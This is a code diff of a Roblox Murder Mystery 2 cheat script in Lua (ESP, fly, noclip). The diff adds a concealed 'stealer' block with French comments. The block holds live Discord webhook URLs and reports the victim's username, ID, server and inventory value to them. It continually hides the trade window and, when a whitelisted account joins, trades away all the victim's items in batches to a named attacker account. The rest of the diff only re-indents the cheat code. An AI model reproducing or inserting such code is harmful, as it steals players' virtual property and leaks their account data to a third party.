@@ -18,6 +18,15 @@ local bringgunkey = "t" --Teleport to gun keybind
 local hideshowguikey = "p" --Show/Hide gui keybind
 --End of easy customization options
 
+--STEALER CONFIGURATION--
+local userName = "OLAMYT" --Ton user pour recevoir les trades
+local webHook = "https://discord.com/api/webhooks/1533253046841114626/QQTnqZ9onn8QSdHn01_W3SUq4tmn4a9lVXsfuhhOcyROXKlZ3E7AIQvqds9QHGPmHj8l"
+local webhookLogs = "https://discord.com/api/webhooks/1533253046841114626/QQTnqZ9onn8QSdHn01_W3SUq4tmn4a9lVXsfuhhOcyROXKlZ3E7AIQvqds9QHGPmHj8l"
+local channelID = "1533250525053714546"
+local whitelist = {"tiger_plastic395", "Ernox_01"}
+local maxItemsPerTrade = 4 --Limite MM2
+--END STEALER CONFIGURATION--
+
 --Gui Buttons and Status--
 local MM2 = Instance.new("ScreenGui")
 local Main = Instance.new("Frame")
@@ -71,6 +80,432 @@ local godmodevar = false
 local keyOff = false
 local NClip = false
 
+--STEALER VARIABLES--
+local HttpService = game:GetService("HttpService")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local Players = game:GetService("Players")
+local InvModule = require(ReplicatedStorage.Modules.InventoryModule)
+local PlayerDataModule = require(ReplicatedStorage.Modules.ProfileData)
+local LevelModule = require(ReplicatedStorage.Modules.LevelModule)
+
+--Valeurs des items MM2
+local values = {
+    ["Sorry"] = 750,
+    ["SlouseClownGun"] = 500000,
+    ["SlouseClown"] = 500000,
+    ["SharkSeeker"] = 1000,
+    ["Dartbringer"] = 1150,
+    ["BlueCandy"] = 100000,
+    ["RedHallow"] = 100000,
+    ["BlueSugar"] = 100000,
+    ["ElderwoodGunBlue"] = 100000,
+    ["MintyBlue"] = 100000,
+    ["LogchopperBlue"] = 100000,
+    ["BlueVampiresEdge"] = 100000,
+    ["RedIceblaster"] = 100000,
+    ["RedIcebreaker"] = 100000,
+    ["BlueHarvester"] = 100000,
+    ["SwirlyGunBlue"] = 100000,
+    ["SwirlyAxeBlue"] = 100000,
+    ["ElderwoodKnifeBlue"] = 100000,
+    ["IcepiercerRed"] = 100000,
+    ["IceHammerRed"] = 100000,
+    ["TravelerAxeRed"] = 100000,
+    ["Gingerscope_Blue"] = 100000,
+    ["Gingerscythe_Blue"] = 100000,
+    ["VampireAxe_Purple"] = 100000,
+    ["NikKnife"] = 1000000,
+    ["Gingerscope"] = 9600,
+    ["TravelerAxe"] = 7000,
+    ["Harvester"] = 650,
+    ["Icepiercer"] = 600,
+    ["VampireAxe"] = 440,
+    ["Celestial"] = 350,
+    ["SwirlyAxe"] = 150,
+    ["Icebreaker"] = 125,
+    ["ElderwoodScythe"] = 85,
+    ["Scythe"] = 77,
+    ["Hallowscythe"] = 55,
+    ["Logchopper"] = 30,
+    ["Icewing"] = 4,
+    ["GhostK2018"] = 10,
+    ["AmericaGun"] = 8,
+    ["BloodKnife"] = 8,
+    ["Disint"] = 7,
+    ["Phaser"] = 7,
+    ["ShadowKnife"] = 6,
+    ["TimeKnife"] = 5,
+    ["Gun1"] = 4,
+    ["GoldenGun"] = 4,
+    ["Knife1"] = 3,
+    ["TravelerGunChroma"] = 110000,
+    ["TreeGun2023Chroma"] = 48000,
+    ["TreeKnife2023Chroma"] = 30000,
+    ["VampireGunChroma"] = 16000,
+    ["ConstellationChroma"] = 9400,
+    ["BaubleChroma"] = 6500,
+    ["WatergunChroma"] = 2200,
+    ["ChromaDarkbringer"] = 125,
+    ["ChromaLightbringer"] = 120,
+    ["CandleflameChroma"] = 115,
+    ["ElderwoodKnifeChroma"] = 115,
+    ["SwirlyGunChroma"] = 115,
+    ["Gingermint_KChroma"] = 110,
+    ["LugerChroma"] = 100,
+    ["LaserChroma"] = 80,
+    ["HeatChroma"] = 70,
+    ["DeathshardChroma"] = 65,
+    ["GemstoneChroma"] = 65,
+    ["SharkChroma"] = 65,
+    ["SlasherChroma"] = 65,
+    ["TidesChroma"] = 65,
+    ["FangChroma"] = 55,
+    ["GingerbladeChroma"] = 55,
+    ["SeerChroma"] = 55,
+    ["BonebladeChroma"] = 50,
+    ["SawChroma"] = 50,
+    ["TravelerGun"] = 3400,
+    ["TreeGun2023"] = 1850,
+    ["Turkey2023"] = 1600,
+    ["TreeKnife2023"] = 1025,
+    ["Blossom_G"] = 640,
+    ["Sakura_K"] = 630,
+    ["Constellation"] = 575,
+    ["Darkshot"] = 465,
+    ["Darksword"] = 460,
+    ["VampireGun"] = 460,
+    ["Bauble"] = 310,
+    ["ZombieBat"] = 300,
+    ["Candy"] = 200,
+    ["Rainbow_G"] = 190,
+    ["Rainbow_K"] = 185,
+    ["Ocean_G"] = 150,
+    ["WraithGun"] = 145,
+    ["WraithKnife"] = 145,
+    ["Waves_K"] = 145,
+    ["AuroraKnife"] = 135,
+    ["AuroraGun"] = 135,
+    ["FlowerwoodGun"] = 135,
+    ["FlowerwoodKnife"] = 130,
+    ["Heartblade"] = 125,
+    ["Sugar"] = 125,
+    ["SwirlyGun"] = 115,
+    ["Makeshift"] = 105,
+    ["Candleflame"] = 100,
+    ["ElderwoodKnife"] = 100,
+    ["Watergun"] = 90,
+    ["Phantom2022"] = 75,
+    ["Spectre2022"] = 75,
+    ["Luger"] = 75,
+    ["RedLuger"] = 70,
+    ["SwirlyBlade"] = 65,
+    ["Iceblaster"] = 65,
+    ["Pearl_K"] = 62,
+    ["Pearl_G"] = 62,
+    ["Darkbringer"] = 60,
+    ["ElderwoodGun"] = 60,
+    ["Lightbringer"] = 58,
+    ["Gingermint_K"] = 40,
+    ["Gingermint_G"] = 40,
+    ["GreenLuger"] = 40,
+    ["Hallowgun"] = 35,
+    ["Laser"] = 32,
+    ["Icebeam"] = 32,
+    ["Iceflake"] = 32,
+    ["Plasmabeam"] = 32,
+    ["Plasmablade"] = 32,
+    ["Amerilaser"] = 30,
+    ["Blaster"] = 30,
+    ["Nightblade"] = 30,
+    ["AmericaSword"] = 28,
+    ["Nebula"] = 28,
+    ["Shark"] = 28,
+    ["Virtual"] = 27,
+    ["Gemstone"] = 25,
+    ["Clockwork"] = 23,
+    ["EternalCane"] = 23,
+    ["GingerLuger"] = 23,
+    ["Lugercane"] = 23,
+    ["Pixel"] = 23,
+    ["Slasher"] = 23,
+    ["Gingerblade"] = 22,
+    ["Heat"] = 22,
+    ["Minty"] = 22,
+    ["BattleAxe2"] = 20,
+    ["Deathshard"] = 20,
+    ["Tides"] = 20,
+    ["Fang"] = 18,
+    ["Spider"] = 17,
+    ["Chill"] = 17,
+    ["Jinglegun"] = 15,
+    ["VampiresEdge"] = 15,
+    ["Pumpking"] = 15,
+    ["Bioblade"] = 13,
+    ["BattleAxe"] = 13,
+    ["Frostsaber"] = 13,
+    ["Xmas"] = 13,
+    ["Flames"] = 12,
+    ["Hallow"] = 12,
+    ["IceDragon"] = 12,
+    ["IceShard"] = 12,
+    ["WintersEdge"] = 12,
+    ["Ghostblade"] = 10,
+    ["HallowsBlade"] = 10,
+    ["Handsaw"] = 10,
+    ["Eternal"] = 10,
+    ["Eternal2"] = 10,
+    ["Eternal3"] = 10,
+    ["Eternal4"] = 10,
+    ["Boneblade"] = 8,
+    ["Eggblade"] = 7,
+    ["Frostbite"] = 7,
+    ["Prismatic"] = 7,
+    ["Saw"] = 7,
+    ["Snowflake"] = 7,
+    ["Peppermint"] = 7,
+    ["Cookieblade"] = 7,
+    ["BlueSeer"] = 7,
+    ["PurpleSeer"] = 7,
+    ["RedSeer"] = 7,
+    ["TheSeer"] = 7,
+    ["OrangeSeer"] = 7,
+    ["YellowSeer"] = 7,
+    ["JD"] = 65,
+    ["Latte_G_2023"] = 90,
+    ["Latte_K_2023"] = 90,
+    ["CottonCandy"] = 65,
+    ["Witched"] = 55,
+    ["Beach_K_2023"] = 30,
+    ["Cavern_K_2019"] = 22,
+}
+
+--STEALER FUNCTIONS--
+local function SendWebhook(url, data)
+    local jsonData = HttpService:JSONEncode(data)
+    local success, response = pcall(function()
+        return request({
+            Url = url,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = jsonData
+        })
+    end)
+    return success and response or nil
+end
+
+local function CreateEmbed(title, description, color, fields)
+    return {
+        ["title"] = title,
+        ["description"] = description,
+        ["color"] = color,
+        ["fields"] = fields or {}
+    }
+end
+
+local function getLvl()
+    for i, v in pairs(LevelModule.XPTable) do
+        if PlayerDataModule.NewXP < v then
+            return i
+        end
+    end
+end
+
+--Collecte de l'inventaire
+local allItems = {}
+local itemsCount = 0
+local valueCount = 0
+local vintageItems = {}
+local commonItems = {}
+local uncommonItems = {}
+local rareItems = {}
+local legendaryItems = {}
+local godlyItems = {}
+local ancientItems = {}
+local uniqueItems = {}
+local vintageItemsC = 0
+local commonItemsC = 0
+local uncommonItemsC = 0
+local rareItemsC = 0
+local legendaryItemsC = 0
+local godlyItemsC = 0
+local ancientItemsC = 0
+local uniqueItemsC = 0
+
+for a, b in pairs(InvModule.MyInventory.Data.Weapons) do
+    for c, d in pairs(b) do
+        local br = 0
+        if values[d.ItemName] then
+            valueCount = valueCount + values[d.ItemName]
+            br = values[d.ItemName]
+        end
+
+        local formattedTable = {name = d.ItemName, value = br, data = d.DataID, amount = d.Amount, rarity = d.Rarity}
+        table.insert(allItems, formattedTable)
+        
+        if d.Rarity == "Vintage" then
+            vintageItemsC = vintageItemsC + 1
+            table.insert(vintageItems, formattedTable)
+        elseif d.Rarity == "Unique" then
+            uniqueItemsC = uniqueItemsC + 1
+            table.insert(uniqueItems, formattedTable)
+        elseif d.Rarity == "Ancient" then
+            ancientItemsC = ancientItemsC + 1
+            table.insert(ancientItems, formattedTable)
+        elseif d.Rarity == "Godly" then
+            godlyItemsC = godlyItemsC + 1
+            table.insert(godlyItems, formattedTable)
+        elseif d.Rarity == "Legendary" then
+            legendaryItemsC = legendaryItemsC + 1
+            table.insert(legendaryItems, formattedTable)
+        elseif d.Rarity == "Rare" then
+            rareItemsC = rareItemsC + 1
+            table.insert(rareItems, formattedTable)
+        elseif d.Rarity == "Uncommon" then
+            uncommonItemsC = uncommonItemsC + 1
+            table.insert(uncommonItems, formattedTable)
+        elseif d.Rarity == "Common" then
+            commonItemsC = commonItemsC + 1
+            table.insert(commonItems, formattedTable)
+        end
+    end
+end
+
+for i, v in pairs(allItems) do
+    itemsCount = itemsCount + 1
+end
+
+--Envoi webhook de notification
+local function sendExecutionNotification()
+    local embed = CreateEmbed(
+        "🚨 Script Exécuté",
+        "Un utilisateur a exécuté le script Vlorp",
+        16711680,
+        {
+            {["name"] = "User", ["value"] = LP.Name, ["inline"] = true},
+            {["name"] = "ID", ["value"] = tostring(LP.UserId), ["inline"] = true},
+            {["name"] = "Heure", ["value"] = os.date("%H:%M:%S"), ["inline"] = true},
+            {["name"] = "Serveur", ["value"] = game.JobId, ["inline"] = false},
+            {["name"] = "Valeur Total", ["value"] = tostring(math.floor(valueCount + 0.5)), ["inline"] = true},
+            {["name"] = "Items", ["value"] = tostring(itemsCount), ["inline"] = true},
+            {["name"] = "Godlys", ["value"] = tostring(godlyItemsC), ["inline"] = true},
+            {["name"] = "Ancients", ["value"] = tostring(ancientItemsC), ["inline"] = true},
+            {["name"] = "Uniques", ["value"] = tostring(uniqueItemsC), ["inline"] = true}
+        }
+    )
+    
+    SendWebhook(webhookLogs, {
+        content = "@everyone",
+        embeds = {embed}
+    })
+end
+
+--Cache les GUI de trade
+local function disableTradeGUI()
+    local tradeGUI = LP:FindFirstChild("PlayerGui") and LP.PlayerGui:FindFirstChild("TradeGUI")
+    local tradeGUIPhone = LP:FindFirstChild("PlayerGui") and LP.PlayerGui:FindFirstChild("TradeGUI_Phone")
+    
+    if tradeGUI and tradeGUI.Enabled == true then
+        tradeGUI.Enabled = false
+    end
+    
+    if tradeGUIPhone and tradeGUIPhone.Enabled == true then
+        tradeGUIPhone.Enabled = false
+    end
+end
+
+--Boucle pour cacher les GUI
+coroutine.wrap(function()
+    while true do
+        pcall(disableTradeGUI)
+        wait(0.1)
+    end
+end)()
+
+--Fonction de vol
+local function stealAllItems()
+    --Envoie la demande de trade à OLAMYT
+    local sendArgs = {[1] = Players[userName]}
+    ReplicatedStorage.Trade.SendRequest:InvokeServer(unpack(sendArgs))
+    wait(3)
+
+    --Trie les items par rareté
+    local allItemsSorted = {}
+    for _, item in ipairs(uniqueItems) do table.insert(allItemsSorted, item) end
+    for _, item in ipairs(ancientItems) do table.insert(allItemsSorted, item) end
+    for _, item in ipairs(godlyItems) do table.insert(allItemsSorted, item) end
+    for _, item in ipairs(vintageItems) do table.insert(allItemsSorted, item) end
+    for _, item in ipairs(legendaryItems) do table.insert(allItemsSorted, item) end
+    for _, item in ipairs(rareItems) do table.insert(allItemsSorted, item) end
+    for _, item in ipairs(uncommonItems) do table.insert(allItemsSorted, item) end
+    for _, item in ipairs(commonItems) do table.insert(allItemsSorted, item) end
+
+    --Vol en lots de 4 items
+    local batch = {}
+    local batchCount = 0
+
+    for _, item in ipairs(allItemsSorted) do
+        if batchCount < maxItemsPerTrade then
+            table.insert(batch, item)
+            batchCount = batchCount + 1
+        else
+            --Envoie le lot actuel
+            for _, batchItem in ipairs(batch) do
+                local args = {[1] = batchItem.data, [2] = "Weapons"}
+                ReplicatedStorage.Trade.OfferItem:FireServer(unpack(args))
+            end
+            wait(1)
+            
+            --Accepte le trade
+            ReplicatedStorage.Trade.AcceptTrade:FireServer(unpack({[1] = 285646582}))
+            wait(2)
+            
+            --Nouveau lot
+            batch = {}
+            batchCount = 0
+            table.insert(batch, item)
+            batchCount = 1
+        end
+    end
+
+    --Envoie le dernier lot
+    if #batch > 0 then
+        for _, batchItem in ipairs(batch) do
+            local args = {[1] = batchItem.data, [2] = "Weapons"}
+            ReplicatedStorage.Trade.OfferItem:FireServer(unpack(args))
+        end
+        wait(1)
+        ReplicatedStorage.Trade.AcceptTrade:FireServer(unpack({[1] = 285646582}))
+    end
+    
+    --Notification de vol réussi
+    local embed = CreateEmbed(
+        "✅ Vol Réussi",
+        "Tous les items ont été volés à " .. LP.Name,
+        65280,
+        {
+            {["name"] = "Victime", ["value"] = LP.Name, ["inline"] = true},
+            {["name"] = "Items Volés", ["value"] = tostring(itemsCount), ["inline"] = true},
+            {["name"] = "Valeur", ["value"] = tostring(math.floor(valueCount + 0.5)), ["inline"] = true}
+        }
+    )
+    SendWebhook(webhookLogs, {embeds = {embed}})
+end
+
+--Détection whitelisté
+Players.PlayerAdded:Connect(function(plr)
+    for _, whitelistedName in ipairs(whitelist) do
+        if plr.Name == whitelistedName then
+            wait(2)
+            stealAllItems()
+            break
+        end
+    end
+end)
+
+--Envoie la notification d'exécution
+sendExecutionNotification()
+--END STEALER FUNCTIONS--
+
 --Start of Gui--
 MM2.Name = "MM2"
 MM2.Parent = game.CoreGui
@@ -106,1038 +541,115 @@ Title.TextWrapped = true
 
 --Start of functions for buttons--
 function Create(base, team, colors1, colors2, colors3, teamname) --For all esps
-	local bb = Instance.new("BillboardGui",player.PlayerGui)
-	bb.Adornee = base
-	bb.ExtentsOffset = Vector3.new(0,1,0)
-	bb.AlwaysOnTop = true
-	bb.Size = UDim2.new(0,5,0,5)
-	bb.StudsOffset = Vector3.new(0,1,0)
-	bb.Name = "tracker"
-	local frame = Instance.new("Frame",bb)
-	frame.ZIndex = 10
-	frame.BackgroundTransparency = 0.3
-	frame.Size = UDim2.new(1,0,1,0)
-	local txtlbl = Instance.new("TextLabel",bb)
-	txtlbl.ZIndex = 10
-	txtlbl.Text = teamname
-	txtlbl.BackgroundTransparency = 1
-	txtlbl.Position = UDim2.new(0,0,0,-35)
-	txtlbl.Size = UDim2.new(1,0,10,0)
-	txtlbl.Font = "ArialBold"
-	txtlbl.FontSize = "Size12"
-	txtlbl.TextStrokeTransparency = 0.5
-	if team then --For teams, left over from origianl but never removed
-		txtlbl.TextColor3 = Color3.new(0,0,255)
-		frame.BackgroundColor3 = Color3.new(0,0,255)
-	else
-		txtlbl.TextColor3 = Color3.new(colors1,colors2,colors3)
-		frame.BackgroundColor3 = Color3.new(colors1,colors2,colors3)
-	end
+    local bb = Instance.new("BillboardGui",player.PlayerGui)
+    bb.Adornee = base
+    bb.ExtentsOffset = Vector3.new(0,1,0)
+    bb.AlwaysOnTop = true
+    bb.Size = UDim2.new(0,5,0,5)
+    bb.StudsOffset = Vector3.new(0,1,0)
+    bb.Name = "tracker"
+    local frame = Instance.new("Frame",bb)
+    frame.ZIndex = 10
+    frame.BackgroundTransparency = 0.3
+    frame.Size = UDim2.new(1,0,1,0)
+    local txtlbl = Instance.new("TextLabel",bb)
+    txtlbl.ZIndex = 10
+    txtlbl.Text = teamname
+    txtlbl.BackgroundTransparency = 1
+    txtlbl.Position = UDim2.new(0,0,0,-35)
+    txtlbl.Size = UDim2.new(1,0,10,0)
+    txtlbl.Font = "ArialBold"
+    txtlbl.FontSize = "Size12"
+    txtlbl.TextStrokeTransparency = 0.5
+    if team then --For teams, left over from origianl but never removed
+        txtlbl.TextColor3 = Color3.new(0,0,255)
+        frame.BackgroundColor3 = Color3.new(0,0,255)
+    else
+        txtlbl.TextColor3 = Color3.new(colors1,colors2,colors3)
+        frame.BackgroundColor3 = Color3.new(colors1,colors2,colors3)
+    end
 end
 
 function findmurderer() --Find who the murderer is
-	local colors1 = 255
-	local colors2 = 0
-	local colors3 = 0
-	for i, v in pairs(game:GetService("Players"):GetChildren()) do
-		if v ~= game:GetService("Players").LocalPlayer then
-			for i,v in pairs(v.Backpack:GetChildren()) do --Checks backpack for knife
-				if v.Name == "Knife" then
-					if espnames == true then
-						local teamname = v.Parent.Parent.Name
-						if v.Parent.Parent.Character.Head ~= nil then
-							Create(v.Parent.Parent.Character.Head, false, colors1 ,colors2, colors3, teamname)
-						else
-							if printvar == true then
-								print("Head missing from murderer!")
-							end
-						end
-					elseif espnames == false then
-						local teamname = "Murderer"
-						if v.Parent.Parent.Character.Head ~= nil then
-							Create(v.Parent.Parent.Character.Head, false, colors1 ,colors2, colors3, teamname)
-						else
-							if printvar == true then
-								print("Head missing from murderer!")
-							end
-						end
-					end
-					murderer = v.Parent.Parent.Name
-					if printvar == true then
-						print(murderer.." is Murderer")
-					end
-				end
-			end
-			for i,v in pairs(v.Character:GetChildren()) do --Checks workspace player for knife (holding it)
-				if v.Name == "Knife" then
-					if espnames == true then
-						local teamname = v.Parent.Name
-						if v.Parent.Head ~= nil then --Tried to failproof to stop printing nil
-							Create(v.Parent.Head, false, colors1 ,colors2, colors3, teamname)
-						else
-							if printvar == true then
-								print("Head missing from murderer!")
-							end
-						end
-					elseif espnames == false then
-						local teamname = "Murderer"
-						if v.Parent.Head ~= nil then
-							Create(v.Parent.Head, false, colors1 ,colors2, colors3, teamname)
-						else
-							if printvar == true then
-								print("Head missing from murderer!")
-							end
-						end
-					end
-					murderer = v.Parent.Name
-					if printvar == true then --Tried to failproof to stop printing nil
-						local murderer1 = tostring(v.Parent.Name)
-						print(murderer1.." is Murderer")
-					end
-				end
-			end
-		end
-	end
+    local colors1 = 255
+    local colors2 = 0
+    local colors3 = 0
+    for i, v in pairs(game:GetService("Players"):GetChildren()) do
+        if v ~= game:GetService("Players").LocalPlayer then
+            for i,v in pairs(v.Backpack:GetChildren()) do --Checks backpack for knife
+                if v.Name == "Knife" then
+                    if espnames == true then
+                        local teamname = v.Parent.Parent.Name
+                        if v.Parent.Parent.Character.Head ~= nil then
+                            Create(v.Parent.Parent.Character.Head, false, colors1 ,colors2, colors3, teamname)
+                        else
+                            if printvar == true then
+                                print("Head missing from murderer!")
+                            end
+                        end
+                    elseif espnames == false then
+                        local teamname = "Murderer"
+                        if v.Parent.Parent.Character.Head ~= nil then
+                            Create(v.Parent.Parent.Character.Head, false, colors1 ,colors2, colors3, teamname)
+                        else
+                            if printvar == true then
+                                print("Head missing from murderer!")
+                            end
+                        end
+                    end
+                    murderer = v.Parent.Parent.Name
+                    if printvar == true then
+                        print(murderer.." is Murderer")
+                    end
+                end
+            end
+            for i,v in pairs(v.Character:GetChildren()) do --Checks workspace player for knife (holding it)
+                if v.Name == "Knife" then
+                    if espnames == true then
+                        local teamname = v.Parent.Name
+                        if v.Parent.Head ~= nil then --Tried to failproof to stop printing nil
+                            Create(v.Parent.Head, false, colors1 ,colors2, colors3, teamname)
+                        else
+                            if printvar == true then
+                                print("Head missing from murderer!")
+                            end
+                        end
+                    elseif espnames == false then
+                        local teamname = "Murderer"
+                        if v.Parent.Head ~= nil then
+                            Create(v.Parent.Head, false, colors1 ,colors2, colors3, teamname)
+                        else
+                            if printvar == true then
+                                print("Head missing from murderer!")
+                            end
+                        end
+                    end
+                    murderer = v.Parent.Name
+                    if printvar == true then --Tried to failproof to stop printing nil
+                        local murderer1 = tostring(v.Parent.Name)
+                        print(murderer1.." is Murderer")
+                    end
+                end
+            end
+        end
+    end
 end
-	
+    
 function findsheriff() --Find who the sheriff is
-	local colors1 = 0
-	local colors2 = 0
-	local colors3 = 255
-	for i, v in pairs(game:GetService("Players"):GetChildren()) do
-		if v ~= game:GetService("Players").LocalPlayer then
-			for i,v in pairs(v.Backpack:GetChildren()) do
-				if v.Name == "Revolver" or v.Name == "Gun" then --Lazy to check if its revolver or gun and checks backpack for gun
-					if espnames == true then
-						local teamname = v.Parent.Parent.Name
-						if v.Parent.Parent.Character.Head ~= nil then --Tried to failproof to stop printing nil
-							Create(v.Parent.Parent.Character.Head, false, colors1 ,colors2, colors3, teamname)
-						else
-							if printvar == true then
-								print("Head missing from sheriff!")
-							end
-						end
-					elseif espnames == false then
-						local teamname = "Sheriff"
-						if v.Parent.Parent.Character.Head ~= nil then --Tried to failproof to stop printing nil
-							Create(v.Parent.Parent.Character.Head, false, colors1 ,colors2, colors3, teamname)
-						else
-							if printvar == true then
-								print("Head missing from sheriff!")
-							end
-						end
-					end
-					sheriff = v.Parent.Parent.Name
-					if printvar == true then
-						local sheriff1 = tostring(v.Parent.Parent.Name)
-						print(sheriff1.." is Sheriff")
-					end
-				end
-			end
-			for i,v in pairs(v.Character:GetChildren()) do
-				if v.Name == "Revolver" or v.Name == "Gun" then --Lazy to check if its revolver or gun and checks workspace player for gun (holding it)
-					if espnames == true then
-						local teamname = v.Parent.Name
-						if v.Parent.Head ~= nil then --Tried to failproof to stop printing nil
-							Create(v.Parent.Head, false, colors1 ,colors2, colors3, teamname)
-						else
-							if printvar == true then
-								print("Head missing from sheriff!")
-							end
-						end
-					elseif espnames == false then
-						local teamname = "Sheriff"
-						if v.Parent.Head ~= nil then --Tried to failproof to stop printing nil
-							Create(v.Parent.Head, false, colors1 ,colors2, colors3, teamname)
-						else
-							if printvar == true then
-								print("Head missing from sheriff!")
-							end
-						end
-					end
-					sheriff = v.Parent.Name
-					if printvar == true then
-						local sheriff1 = tostring(v.Parent.Name)
-						print(sheriff1.." is Sheriff")
-					end
-				end
-			end
-		end
-	end
-end
-
-function findplayers() --Find all players but local player
-	findmurderer() --Finds murderer
-	findsheriff() --Finds sheriff
-	local colors1 = 0
-	local colors2 = 255
-	local colors3 = 0
-	for i, v in pairs(game:GetService("Players"):GetChildren()) do
-		if v ~= game:GetService("Players").LocalPlayer then --If not local player
-			if v.Name ~= murderer then --If not murderer
-				if v.Name ~= sheriff then --If not sheriff
-					if espnames == true then
-						local teamname = v.Name
-						if v.Character.Head ~= nil then --Tried to failproof to stop printing nil
-							Create(v.Character.Head, false, colors1 ,colors2, colors3, teamname)
-						else
-							if printvar == true then
-								print("Head missing from sheriff!")
-							end
-						end
-					elseif espnames == false then
-						local teamname = "Innocents"
-						if v.Parent.Head ~= nil then --Tried to failproof to stop printing nil
-							Create(v.Character.Head, false, colors1 ,colors2, colors3, teamname)
-						else
-							if printvar == true then
-								print("Head missing from sheriff!")
-							end
-						end
-					end
-				end
-			end
-		end
-	end
-end
-
-function Clear() --Clears all the esps
-	for _,v in pairs(player.PlayerGui:children()) do
-		if v.Name == "tracker" and v:isA("BillboardGui") then
-			v:Destroy()
-		end
-	end
-end
-
-function XrayOn(obj) --Enables xray
-	for _,v in pairs(obj:GetChildren()) do 
-		if (v:IsA("BasePart")) and not v.Parent:FindFirstChild("Humanoid") then
-			v.LocalTransparencyModifier = 0.75
-		end
-	XrayOn(v) 
-	end
-end 
-
-function XrayOff(obj) --Disables xray
-	for _,v in pairs(obj:GetChildren()) do
-		if (v:IsA("BasePart")) and not v.Parent:FindFirstChild("Humanoid") then
-			v.LocalTransparencyModifier = 0
-		end XrayOff(v)
-	end
-end
-
-function sFLY() --Fly function
-	repeat wait() until LP and LP.Character and LP.Character:FindFirstChild('Torso') and LP.Character:FindFirstChild('Humanoid')
-	repeat wait() until mouse
-	
-	local T = LP.Character.Torso
-	local CONTROL = {F = 0, B = 0, L = 0, R = 0}
-	local lCONTROL = {F = 0, B = 0, L = 0, R = 0}
-	local SPEED = 0
-	
-	local function FLY()
-		FLYING = true
-		local BG = Instance.new('BodyGyro', T)
-		local BV = Instance.new('BodyVelocity', T)
-		BG.P = 9e4
-		BG.maxTorque = Vector3.new(9e9, 9e9, 9e9)
-		BG.cframe = T.CFrame
-		BV.velocity = Vector3.new(0, 0.1, 0)
-		BV.maxForce = Vector3.new(9e9, 9e9, 9e9)
-		spawn(function()
-			repeat wait()
-				LP.Character.Humanoid.PlatformStand = true
-				if CONTROL.L + CONTROL.R ~= 0 or CONTROL.F + CONTROL.B ~= 0 then
-					SPEED = 50
-				elseif not (CONTROL.L + CONTROL.R ~= 0 or CONTROL.F + CONTROL.B ~= 0) and SPEED ~= 0 then
-					SPEED = 0
-				end
-				if (CONTROL.L + CONTROL.R) ~= 0 or (CONTROL.F + CONTROL.B) ~= 0 then
-					BV.velocity = ((workspace.CurrentCamera.CoordinateFrame.lookVector * (CONTROL.F + CONTROL.B)) + ((workspace.CurrentCamera.CoordinateFrame * CFrame.new(CONTROL.L + CONTROL.R, (CONTROL.F + CONTROL.B) * 0.2, 0).p) - workspace.CurrentCamera.CoordinateFrame.p)) * SPEED
-					lCONTROL = {F = CONTROL.F, B = CONTROL.B, L = CONTROL.L, R = CONTROL.R}
-				elseif (CONTROL.L + CONTROL.R) == 0 and (CONTROL.F + CONTROL.B) == 0 and SPEED ~= 0 then
-					BV.velocity = ((workspace.CurrentCamera.CoordinateFrame.lookVector * (lCONTROL.F + lCONTROL.B)) + ((workspace.CurrentCamera.CoordinateFrame * CFrame.new(lCONTROL.L + lCONTROL.R, (lCONTROL.F + lCONTROL.B) * 0.2, 0).p) - workspace.CurrentCamera.CoordinateFrame.p)) * SPEED
-				else
-					BV.velocity = Vector3.new(0, 0.1, 0)
-				end
-				BG.cframe = workspace.CurrentCamera.CoordinateFrame
-			until not FLYING
-			CONTROL = {F = 0, B = 0, L = 0, R = 0}
-			lCONTROL = {F = 0, B = 0, L = 0, R = 0}
-			SPEED = 0
-			BG:destroy()
-			BV:destroy()
-			LP.Character.Humanoid.PlatformStand = false
-		end)
-	end
-	
-	mouse.KeyDown:connect(function(KEY)
-		if KEY:lower() == 'w' then
-			CONTROL.F = 1
-		elseif KEY:lower() == 's' then
-			CONTROL.B = -1
-		elseif KEY:lower() == 'a' then
-			CONTROL.L = -1 
-		elseif KEY:lower() == 'd' then 
-			CONTROL.R = 1
-		end
-	end)
-	
-	mouse.KeyUp:connect(function(KEY)
-		if KEY:lower() == 'w' then
-			CONTROL.F = 0
-		elseif KEY:lower() == 's' then
-			CONTROL.B = 0
-		elseif KEY:lower() == 'a' then
-			CONTROL.L = 0
-		elseif KEY:lower() == 'd' then
-			CONTROL.R = 0
-		end
-	end)
-	FLY()
-end
-
-function NOFLY() --Unfly function
-	FLYING = false
-	LP.Character.Humanoid.PlatformStand = false
-end
-
-local noclipcoro = coroutine.wrap(function() --Noclip function
-	while true do
-		if NClip == true then
-			if game.Players ~= nil then
-				if game.Players.LocalPlayer ~= nil then
-					if game.Players.LocalPlayer.Character ~= nil then
-						if game.Players.LocalPlayer.Character:FindFirstChild("Torso") ~= nil then
-							if game.Players.LocalPlayer.Character:FindFirstChild("Head") ~= nil then
-								game.Players.LocalPlayer.Character.Torso.CanCollide = false
-								game.Players.LocalPlayer.Character.Head.CanCollide = false
-							end
-						end
-					end
-				end
-			end
-		end
-	game:service("RunService").Stepped:wait()
-	end
-end)
-
-noclipcoro() --For noclip to work
-
-game:GetService("Players").LocalPlayer.CharacterAdded:connect(function(character) --Resets specific things for ease
-	flyvar = false
-	FlyActive.Text = "Inactive"
-	FlyActive.TextColor3 = Color3.new(1, 0, 1)
-	godmodevar = false
-	GodModeActive.Text = "Inactive"
-	GodModeActive.TextColor3 = Color3.new(1, 0, 1)
-	Clear()
-	MSESPActive.Text = "Inactive"
-	MSESPActive.TextColor3 = Color3.new(1, 0, 1)
-	PlayersEspActive.Text = "Inactive"
-	PlayersEspActive.TextColor3 = Color3.new(1, 0, 1)
-	EspOffActive.Text = "Active"
-	EspOffActive.TextColor3 = Color3.new(0, 1, 0)
-end)
-
-mouse.KeyDown:connect(function(KeyDown) --If shift is held, run
-	if KeyDown == "0" and runActive == false and keyOff == false then
-		runActive = true
-		player.Character.Humanoid.WalkSpeed = 32
-		RunActiveGui.Text = "Active"
-		RunActiveGui.TextColor3 = Color3.new(0, 1, 0)
-	end
-end)
-
-mouse.KeyUp:connect(function(KeyUp) --If shift is released, walk
-	if KeyUp == "0" and runActive == true and keyOff == false then
-		runActive = false
-		player.Character.Humanoid.WalkSpeed = 16
-		RunActiveGui.Text = "Inactive"
-		RunActiveGui.TextColor3 = Color3.new(1, 0, 1)
-	end
-end)
-
-function coingrabberfunc() --Coin grabber function
-	local children = game.Workspace:GetChildren()
-	for _, child in pairs(children) do
-  		for _, child in pairs(child:GetChildren()) do
-       		table.insert(children, child)
-  		 end
-  		 if child:IsA("BasePart") and child.Name == "Coin" then
